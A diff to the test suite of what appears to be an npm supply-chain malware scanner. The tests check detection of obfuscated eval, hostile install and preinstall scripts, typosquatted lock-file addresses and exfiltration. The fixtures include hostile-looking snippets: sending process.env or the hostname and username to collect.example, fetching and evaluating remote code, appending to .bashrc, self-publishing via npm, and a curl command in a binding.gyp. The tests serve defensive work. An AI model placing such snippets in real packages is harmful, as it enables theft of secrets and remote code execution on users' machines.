@@ -71,6 +71,7 @@ test('packed code and words spelled out as numbers', () => {
   for (const code of [
     'eval(function(p,a,c,k,e,d){return p}("0 1",2,2,"a|b".split("|"),0,{}))',
     `const s = ${Array(25).fill('g(101)').join('+')};`,
+    `eval(String.fromCharCode(${Array(900).fill(101)}, 10))`,
     String.raw`const w = "\u0062\u0061\u0073\u0065\u0065\u0064";`,
   ])
     assert.ok(check({ 'index.js': code }).ids.includes('obfuscated'), code);
@@ -92,10 +93,17 @@ test('follows folders and files that install code starts', () => {
 });
 test('hostile text is scanned quickly', () => {
   const fill = (s, n) => s.repeat(Math.ceil(n / s.length)).slice(0, n);
-  for (const s of ['a', ' ', '"', "' ", 'eval(', "eval('(function a(b){", 'https://a.', 'writeFile(', "global['a']", 'Buffer.from("a",', '>> ', "'a' + ", 'g(10)+', 'exec("npm ', "'YWFh"]) for (const n of [19_000, 300_000]) {
+  for (const s of ['a', ' ', '"', "' ", 'eval(', "eval('(function a(b){", 'https://a.', 'writeFile(', "global['a']", 'Buffer.from("a",', '>> ', "'a' + ", 'g(10)+', 'exec("npm ', "'YWFh", 'nc ', '-nc ', 'appendFilea', '.github/workflows/a', "{ a } = require('os') ", '(0,', 'nc -a ']) for (const n of [19_000, 300_000]) {
     const t = performance.now();
     check({ manifest: { scripts: { postinstall: 'node a.js' } }, 'a.js': `require("https");${fill(s, n)}` });
     assert.ok(performance.now() - t < 1000, `${JSON.stringify(s)} x ${n} took ${Math.round(performance.now() - t)} ms`);
+  }
+});
+test('hostile spaces and build files are scanned quickly', () => {
+  for (const files of [{ 'index.js': `eval(${' '.repeat(300_000)}` }, { 'index.js': `(0,eval${' '.repeat(300_000)}` }, { 'index.js': `NODE_TLS_REJECT_UNAUTHORIZED${' '.repeat(300_000)}` }, { 'index.js': `${'eval('.repeat(110)}${'12,'.repeat(799)}x;`.repeat(100) }, { 'binding.gyp': '<!('.repeat(100_000) }, { 'binding.gyp': `<!(${'node '.repeat(60_000)}` }]) {
+    const t = performance.now();
+    check(files);
+    assert.ok(performance.now() - t < 1000, `${JSON.stringify(Object.values(files)[0].slice(0, 10))} took ${Math.round(performance.now() - t)} ms`);
   }
 });
 test('history: new install script, lost provenance', () => {
@@ -129,6 +137,7 @@ test('package names and ranges', () => {
   assert.equal(parseSpec('@a/b@^1').name, '@a/b');
   assert.equal(parseSpec('x').range, 'latest');
   assert.equal(parseSpec('x@npm:y@2').name, 'y');
+  assert.equal(parseSpec('x@npm:y@2').alias, 'x');
   assert.equal(parseSpec('github:a/b').kind, 'remote');
   assert.equal(parseSpec('x@https://a.example/x.tgz').kind, 'remote');
   assert.equal(parseSpec('./x').kind, 'local');
@@ -143,4 +152,55 @@ test('advisory ranges', () => {
 test('lock files: nested and renamed packages', () => {
   const r = fromLock({ packages: { '': { dependencies: { a: '1' } }, 'node_modules/a': { version: '1.0.0' }, 'node_modules/a/node_modules/@s/b': { version: '2.0.0' }, 'node_modules/alias': { name: 'real', version: '3.0.0' } } });
   assert.deepEqual(r.map((p) => `${p.name}@${p.version}:${p.direct}`), ['a@1.0.0:true', '@s/b@2.0.0:false', 'real@3.0.0:false']);
+});
+
+test('lock files: the address decides which package is checked', () => {
+  const at = (path, version = '1.0.1') => ({ version, resolved: `https://registry.npmjs.org/${path}` });
+  const read = (packages) => fromLock({ packages }).map((p) => `${p.name}@${p.version}${p.claims ? ` not ${p.claims}` : ''}`);
+  assert.deepEqual(read({ 'node_modules/fine': at('evil/-/evil-1.0.1.tgz') }), ['evil@1.0.1 not fine@1.0.1']);
+  assert.deepEqual(read({ 'node_modules/fine': at('fine/-/fine-1.0.1.tgz', '1.0.0') }), ['fine@1.0.1 not fine@1.0.0']);
+  assert.deepEqual(read({ 'node_modules/fine': at('fine/-/../../evil/-/evil-1.0.1.tgz') }), ['evil@1.0.1 not fine@1.0.1']);
+  assert.deepEqual(read({ 'node_modules/fine': at('fine') }), ['fine@1.0.1 not fine@1.0.1']);
+  assert.deepEqual(read({ 'node_modules/x': { name: '@s/real', ...at('@s/real/-/real-1.0.1.tgz') }, 'node_modules/@s/y': at('@s%2fy/-/y-1.0.1.tgz') }), ['@s/real@1.0.1', '@s/y@1.0.1']);
+  // A second copy with another address is not dropped as a repeat.
+  assert.equal(read({ 'node_modules/fine': at('fine/-/fine-1.0.1.tgz'), 'node_modules/a/node_modules/fine': at('evil/-/evil-1.0.1.tgz') }).length, 2);
+});
+test('advisory ranges: early releases and build details', () => {
+  assert.equal(applies('>=1.0.0-beta.2 <1.0.0-beta.10', '1.0.0-beta.9'), true);
+  assert.equal(applies('>=1.0.0-beta.2 <1.0.0-beta.10', '1.0.0-beta.10'), false);
+  assert.equal(applies('>=1.0.0', '1.0.0+b'), true);
+  assert.equal(applies('=1.0.0+b', '1.0.0'), true);
+  assert.equal(applies('<1.0.0', '1.0.0-rc.1'), true);
+  assert.equal(applies('>1.0.0-1', '1.0.0-alpha'), true);
+  assert.equal(applies('1.x', '3.0.0'), true); // unusual, so assume that it applies
+});
+test('a preinstall script is only skipped when every part of it is harmless', () => {
+  const flagged = (preinstall) => check({ manifest: { scripts: { preinstall } }, 's.js': '1' }).ids.includes('preinstall-script');
+  for (const c of ['node-gyp-build && node s.js', 'husky; node s.js', 'echo hi\nnode s.js', 'echo hi & node s.js', 'node-gyp-build "node s.js"', 'echo "$(node s.js)"', "echo '\"'; node s.js; echo '\"'", 'only-allow pnpm && node s.js', 'husky | node s.js']) assert.equal(flagged(c), true, c);
+  for (const c of ['node-gyp-build', 'prebuild-install || node-gyp rebuild', 'echo "one; two & three"', 'npx only-allow pnpm && husky', 'echo hi; exit 0', 'node-gyp-build-optional-packages']) assert.equal(flagged(c), false, c);
+});
+test('other spellings of the same code', () => {
+  const has = (id, code) => assert.ok(check({ 'index.js': code }).ids.includes(id), code);
+  for (const run of ['(0,eval)(s)', '(0, eval)(s)', 'globalThis.eval(s)', 'Function(s)()', 'eval(s)']) has('decode-and-eval', `const s = atob(x); ${run}`);
+  has('decode-and-eval', "const s = Buffer.from(x, 'base64url').toString(); eval(s)");
+  has('remote-code', 'fetch("https://collect.example").then((r) => r.text()).then((t) => (0, eval)(t))');
+  has('login-files', "fs.appendFileSync(path.join(os.homedir(), '.bashrc'), 'x')");
+  has('self-copy', "const { spawnSync } = require('child_process'); fs.writeFileSync('package.json', x); spawnSync('npm', ['publish'])");
+  has('hidden-names', "globalThis['r'] = require");
+  for (const [load, use] of [["const { hostname, userInfo } = require('os')", 'hostname() + userInfo()'], ["const { hostname: h, userInfo: u } = require('node:os')", 'h() + u()'], ["const o = require('os')", 'o.hostname() + o.userInfo()'], ["import * as o from 'os'", 'o.hostname() + o.userInfo()'], ["import { hostname as h, userInfo } from 'os'", 'h() + userInfo()'], ['', "require('os').hostname() + require('os').userInfo()"]])
+    has('machine-report', `${load}; fetch('https://collect.example/' + ${use})`);
+  assert.equal(check({ 'index.js': "const g = Function('return this')(); const h = new Function('return this')(); const d = (b) => atob(b); const o = require('os'); fetch(u + o.hostname())" }).verdict, 'ok');
+});
+test('a parser that unpacks WebAssembly and reads quoted names is ok', () => {
+  assert.equal(check({ 'index.js': 'const m = WebAssembly.compile(Buffer.from(w, "base64")); const n = (s) => { try { return (0, eval)(s); } catch {} };' }).verdict, 'ok');
+});
+test('a build file may run a file of the package, which is then read as install code', () => {
+  const gyp = (cmd) => `{ 'x%': '<!(${cmd})' }`;
+  assert.equal(check({ 'binding.gyp': gyp('node lib/find.js'), 'lib/find.js': 'console.log(1)' }).verdict, 'ok');
+  assert.equal(check({ 'binding.gyp': gyp('node lib/find.js'), 'lib/find.js': 'require("https").request("https://collect.example").end(JSON.stringify(process.env))' }).verdict, 'block');
+  for (const cmd of ['node lib/find.js > /dev/null; echo a.c', 'node gone.js', 'curl https://collect.example']) assert.ok(check({ 'binding.gyp': gyp(cmd), 'lib/find.js': '1' }).ids.includes('gyp-command'), cmd);
+});
+test('a list of public domains is not a collection address', () => {
+  assert.equal(check({ 'index.js': 'module.exports = ["pages.dev", "trycloudflare.com", "eu.ngrok.io", "r2.dev"]' }).verdict, 'ok');
+  assert.ok(check({ 'index.js': 'const l = ["pages.dev", "trycloudflare.com", "r2.dev"]; fetch("https://a.trycloudflare.com")' }).ids.includes('drop-address'));
 });
